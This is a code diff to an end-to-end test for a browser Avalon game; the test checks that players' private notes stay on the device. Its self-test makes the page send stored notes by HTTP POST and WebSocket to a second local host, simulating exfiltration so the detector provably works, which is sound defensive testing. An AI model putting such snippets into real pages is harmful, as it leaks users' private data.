@@ -2,8 +2,9 @@
 //
 //   node tests/e2e/notes-stay-local.mjs <generated site dir> [chrome path] [--self-test-leak]
 //
-// With --self-test-leak the page is made to send its notes once over HTTP and once over the live
-// connection, and the check has to fail: that shows it would catch a real leak.
+// With --self-test-leak the page is made to send its notes over HTTP and over the live connection to
+// the room server, and over HTTP and a WebSocket to another host; the check has to fail: that shows
+// it would catch a real leak.
 //
 // The site dir is the output of `nuxt generate` built with
 // NUXT_APP_BASE_URL=/avalon_role_setting/ and NUXT_PUBLIC_MULTIPLAYER_API=https://rooms.example.
@@ -11,8 +12,10 @@
 // that answers like the real one and records every request and live message the page sends.
 // Notes are written, a vote is sent, the page is reloaded and the room goes back to the lobby;
 // then nothing the page sent may carry a note, and the page may have talked to no other host.
+// Chrome's own record is read too: every request, every WebSocket opened and every frame sent on one.
 // It stops on its own when the machine has less than 600 MB of memory available.
 import { spawn } from 'node:child_process'
+import { createHash } from 'node:crypto'
 import { mkdtempSync, readFileSync, rmSync, statSync, existsSync } from 'node:fs'
 import { createServer } from 'node:http'
 import { tmpdir } from 'node:os'
@@ -44,7 +47,7 @@ const players = [1, 2, 3, 4, 5].map((seat) => ({ id: `p-${seat}`, name: `玩家$
 const view = {
   roomCode: CODE, phase: 'playing', table: 'round', players, playerId: 'p-1', role: roles[0],
   game: {
-    step: 4, stage: 'vote', quest: 1, leader: 2, rejects: 0, teamSize: 2, failsNeeded: 1, team: [2, 3],
+    id: 'g-1', step: 4, stage: 'vote', quest: 1, leader: 2, rejects: 0, teamSize: 2, failsNeeded: 1, team: [2, 3],
     voted: [], played: [], myVote: null, myCard: null, history: [], results: [], canAssassinate: false, ended: null, roles: null
   }
 }
@@ -118,6 +121,21 @@ const server = createServer((req, res) => {
 await new Promise((resolve) => server.listen(0, '127.0.0.1', resolve))
 const ORIGIN = `http://127.0.0.1:${server.address().port}`
 
+// --- another host, for the self-test to leak to: takes any request and opens any WebSocket ---
+const upgraded = []
+const elsewhere = createServer((req, res) => {
+  res.writeHead(204, { 'Access-Control-Allow-Origin': '*' })
+  res.end()
+})
+elsewhere.on('upgrade', (req, sock) => {
+  const accept = createHash('sha1').update(`${req.headers['sec-websocket-key']}258EAFA5-E914-47DA-95CA-C5AB0DC85B11`).digest('base64')
+  sock.on('error', () => {})
+  sock.write(`HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Accept: ${accept}\r\n\r\n`)
+  upgraded.push(sock)
+})
+await new Promise((resolve) => elsewhere.listen(0, '127.0.0.2', resolve))
+const ELSEWHERE = `127.0.0.2:${elsewhere.address().port}`
+
 // --- headless Chrome over the DevTools protocol ---
 const profile = mkdtempSync(join(tmpdir(), 'avalon-notes-'))
 const chrome = spawn(CHROME, ['--headless=new', '--remote-debugging-port=0', `--user-data-dir=${profile}`, '--no-first-run', '--no-default-browser-check',
@@ -128,7 +146,9 @@ function finish(code) {
   finished = true
   clearInterval(guard)
   try { chrome.kill('SIGKILL') } catch { /* already gone */ }
+  for (const sock of upgraded) sock.destroy()
   server.close()
+  elsewhere.close()
   setTimeout(() => { try { rmSync(profile, { recursive: true, force: true }) } catch { /* left for the system */ } process.exit(code) }, 300)
 }
 // Memory guard: below 600 MB available, stop at once.
@@ -200,11 +220,13 @@ try {
   await click('.note-picker .pick-button', '壞人')
   check('筆記記上了：2 號「猜 梅林」、3 號「猜 壞人」', JSON.stringify(await shownNotes()) === JSON.stringify(['', '猜 梅林', '猜 壞人', '', '']), JSON.stringify(await shownNotes()))
   const record = JSON.parse(await saved() ?? 'null')
-  check('筆記只存在這支手機：座位、步數、進度和猜測，沒有角色', JSON.stringify(record) === JSON.stringify({ player: 'p-1', step: 4, progress: 0, notes: NOTES }), JSON.stringify(record))
+  check('筆記只存在這支手機：座位、這一場的編號、步數、進度和猜測，沒有角色', JSON.stringify(record) === JSON.stringify({ player: 'p-1', game: 'g-1', step: 4, progress: 0, notes: NOTES }), JSON.stringify(record))
 
   if (SELF_TEST) {
     await evaluate(`fetch('${API}/api/rooms/${CODE}/ready', { method: 'POST', body: localStorage.getItem('avalon-notes:${CODE}') })`)
     await evaluate(`new WebSocket('${API.replace(/^http/, 'ws')}/x').send(localStorage.getItem('avalon-notes:${CODE}'))`)
+    await evaluate(`fetch('http://${ELSEWHERE}/leak', { method: 'POST', body: localStorage.getItem('avalon-notes:${CODE}') }).catch(() => {})`)
+    await evaluate(`new Promise((done) => { const s = new WebSocket('ws://${ELSEWHERE}/leak'); s.onopen = () => { s.send(localStorage.getItem('avalon-notes:${CODE}')); setTimeout(done, 300) }; s.onerror = () => done() })`)
   }
   await click('.game-act button', '贊成')
   await click('.game-act button', '確定送出')
@@ -234,6 +256,11 @@ try {
   const foreign = requests.filter((request) => !request.url.startsWith(ORIGIN) && !request.url.startsWith('data:'))
   check(`頁面沒有連到別的地方：${requests.length} 個請求都在本機站`, foreign.length === 0, JSON.stringify(foreign.map((request) => request.url)))
   check('頁面自己的請求也沒有帶筆記', requests.every((request) => !NOTE_WORDS.some((word) => `${request.url} ${request.postData ?? ''}`.includes(word))))
+  // WebSockets the page opened itself (the room server's live connection is the fake's, not Chrome's).
+  const opened = events.filter((event) => event.method === 'Network.webSocketCreated').map((event) => event.params.url)
+  check(`頁面沒有開別的即時連線：開了 ${opened.length} 條`, opened.length === 0, JSON.stringify(opened))
+  const frames = events.filter((event) => event.method === 'Network.webSocketFrameSent').map((event) => event.params.response?.payloadData ?? '')
+  check(`即時連線送出的內容沒有筆記：${frames.length} 則`, frames.every((data) => !NOTE_WORDS.some((word) => data.includes(word))), JSON.stringify(frames))
 } catch (error) {
   check('流程沒有中斷', false, error.message)
 }
